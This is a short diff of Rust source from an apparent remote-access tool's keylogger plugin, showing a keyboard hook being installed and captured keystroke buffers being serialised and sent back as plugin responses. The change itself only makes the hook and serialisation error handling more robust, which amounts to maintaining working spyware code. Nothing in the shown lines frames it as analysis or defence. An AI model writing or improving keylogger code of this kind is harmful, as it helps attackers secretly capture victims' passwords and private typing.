@@ -164,12 +164,13 @@ impl KeyloggerPlugin {
                 0,
             );
 
-            if hook.is_err() {
-                HOOK_THREAD_ID.store(0, Ordering::SeqCst);
-                return;
-            }
-
-            let hhook = hook.unwrap();
+            let hhook = match hook {
+                Ok(h) => h,
+                Err(_) => {
+                    HOOK_THREAD_ID.store(0, Ordering::SeqCst);
+                    return;
+                }
+            };
             
             // Spawn background thread to periodically flush buffer and handle heavy IO/Crypto operations
             let sender_clone = sender.clone();
@@ -211,7 +212,7 @@ impl KeyloggerPlugin {
                                 origin_plugin_id: PLUGIN_KEYLOGGER,
                                 status: shared::protocol::response::ResponseStatus::Success,
                                 message: None,
-                                data: Some(bincode::serialize(&KeyloggerResponse::Keystrokes { buffer: buffer_to_send }).unwrap()),
+                                data: Some(bincode::serialize(&KeyloggerResponse::Keystrokes { buffer: buffer_to_send }).unwrap_or_default()),
                             };
                             let _ = sender_clone.blocking_send(resp);
                         }
